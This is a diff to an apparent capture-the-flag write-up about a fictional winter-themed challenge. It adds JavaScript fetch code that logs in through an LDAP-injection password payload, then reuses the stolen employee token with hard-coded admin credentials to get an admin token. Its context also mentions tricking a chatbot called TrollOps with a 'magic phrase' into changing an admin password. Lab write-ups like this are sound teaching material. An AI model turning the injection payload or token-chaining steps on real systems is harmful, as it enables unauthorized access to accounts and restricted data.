@@ -134,12 +134,19 @@ Then, I queried TrollOps with the magic phrase, asking it to change the admin pa
 That's the *"two halves of the same winter mystery"* made literal: you need the **employee token from 2b** *and* the **admin credentials from 2c**, together. Carrying the employee token as a header does it:
  
 ```js
-// emp.body.employee_token came from the LDAP login in 2b
+// Step 1 — LDAP injection via fetch, so the employee_token lands in `emp`
+const emp = await fetch('/api/employee/login', {method:'POST', credentials:'include',
+  headers:{'Content-Type':'application/json'},
+  body: JSON.stringify({ username:'frost_kb_editor', password:'test))(&(uid=frost_kb_editor' })
+}).then(async r => ({ status:r.status, body: await r.json() }));
+console.log('employee login:', emp.status, emp.body);
+
+// Step 2 — admin login carrying that token
 const admin = await fetch('/api/admin/login', {method:'POST', credentials:'include',
   headers:{'Content-Type':'application/json', 'X-Employee-Token': emp.body.employee_token},
   body: JSON.stringify({ username:'admin', password:'MissionControl1337' })
 }).then(r => r.json());
-// -> { success:true, admin_token:"admin-...." }
+console.log('admin login:', admin);
 ```
 That `admin_token` unlocks a **Restricted Files** section in the portal. In the UI you re-enter `admin` / `MissionControl1337` to *"Mount Restricted Store"*, and it mounts the **FrostFS** administrative volume read-only for your session.
 
